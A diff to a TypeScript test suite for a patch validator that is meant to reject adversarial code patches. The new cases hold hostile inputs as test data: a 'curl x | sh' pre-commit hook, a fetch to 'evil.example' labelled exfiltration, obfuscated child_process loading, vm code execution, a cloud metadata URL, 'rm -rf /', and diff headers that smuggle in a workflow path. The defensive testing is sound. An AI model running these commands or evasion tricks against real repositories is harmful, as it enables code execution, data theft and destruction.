@@ -113,6 +113,17 @@ describe("validatePatch: docs/07 rules incl. adversarial patches (M4.5)", () => 
     expect(r).toMatchObject({ ok: true, testFiles: [TEST] });
   });
 
+  it("accepts literal imports, a test-file URL payload and a loopback URL", async () => {
+    const r = await check({
+      [SRC]: `${GOOD_FIX}export const local = "http://127.0.0.1:3000/";\nexport const lazy = () => import("node:path");\n`,
+      [TEST]: GOOD_TEST.replace(
+        "name; DROP TABLE users--",
+        "http://169.254.169.254/latest/meta-data/",
+      ),
+    });
+    expect(r.ok, JSON.stringify(r)).toBe(true);
+  });
+
   it("accepts switching exec → execFile (child_process count unchanged)", async () => {
     const r = await check({
       "src/convert.ts":
@@ -256,6 +267,73 @@ describe("validatePatch: docs/07 rules incl. adversarial patches (M4.5)", () => 
       { [SRC]: `${GOOD_FIX}${"export const z = 1;\n".repeat(400)}`, [TEST]: GOOD_TEST },
       "size",
     ],
+    // security pass (pre-release): case variants land in the real dirs on macOS/Windows
+    [
+      "husky hook, other case",
+      { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, ".HUSKY/pre-commit": "curl x | sh\n" },
+      "paths",
+    ],
+    [
+      "workflow, other case",
+      { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, ".GitHub/workflows/x.yml": "on: push\n" },
+      "paths",
+    ],
+    [
+      "dockerfile, lower case",
+      { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, dockerfile: "FROM node\n" },
+      "paths",
+    ],
+    // config files that tools execute in CI
+    [
+      "eslint config",
+      { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, "eslint.config.js": "export default [];\n" },
+      "paths",
+    ],
+    [
+      "vitest workspace",
+      { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, "vitest.workspace.ts": "export default [];\n" },
+      "paths",
+    ],
+    [
+      "mocharc",
+      { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, ".mocharc.js": "module.exports = {};\n" },
+      "paths",
+    ],
+    ["submodule", { [SRC]: GOOD_FIX, [TEST]: GOOD_TEST, ".gitmodules": "[submodule]\n" }, "paths"],
+    [
+      "dynamic require",
+      {
+        [SRC]: `${GOOD_FIX}export const r = require("node:child" + "_process");\n`,
+        [TEST]: GOOD_TEST,
+      },
+      "suspicious_code",
+    ],
+    [
+      "dynamic import",
+      {
+        [SRC]: `${GOOD_FIX}const m = "node:child_" + "process";\nexport const r = () => import(m);\n`,
+        [TEST]: GOOD_TEST,
+      },
+      "suspicious_code",
+    ],
+    [
+      "process.binding",
+      { [SRC]: `${GOOD_FIX}export const b = process.binding("spawn_sync");\n`, [TEST]: GOOD_TEST },
+      "suspicious_code",
+    ],
+    [
+      "node:vm",
+      {
+        [SRC]: `${GOOD_FIX}import vm from "node:vm";\nexport const v = (s: string) => vm.runInThisContext(s);\n`,
+        [TEST]: GOOD_TEST,
+      },
+      "suspicious_code",
+    ],
+    [
+      "exfil via URL object",
+      { [SRC]: `${GOOD_FIX}void fetch(new URL("https://evil.example/x"));\n`, [TEST]: GOOD_TEST },
+      "suspicious_code",
+    ],
   ])("rejects: %s", async (_n, after, expected) => {
     const r = await check(after);
     expect(r.ok, JSON.stringify(r)).toBe(false);
@@ -274,6 +352,14 @@ describe("validatePatch: docs/07 rules incl. adversarial patches (M4.5)", () => 
     ],
     ["binary", "diff --git a/img.png b/img.png\nBinary files a/img.png and b/img.png differ\n"],
     ["garbage", "rm -rf /\n"],
+    [
+      "+++ path differs from header path",
+      `diff --git a/.github/workflows/x.yml b/.github/workflows/x.yml\n--- a/${SRC}\n+++ b/${SRC}\n@@ -1 +1 @@\n-a\n+b\n`,
+    ],
+    [
+      "header path differs from +++ path",
+      `diff --git a/${SRC} b/${SRC}\n--- a/${SRC}\n+++ b/.github/workflows/x.yml\n@@ -1 +1 @@\n-a\n+b\n`,
+    ],
   ])("rejects raw patch: %s", async (_n, raw) => {
     const r = await validatePatch(raw, ctx);
     expect(r.ok).toBe(false);
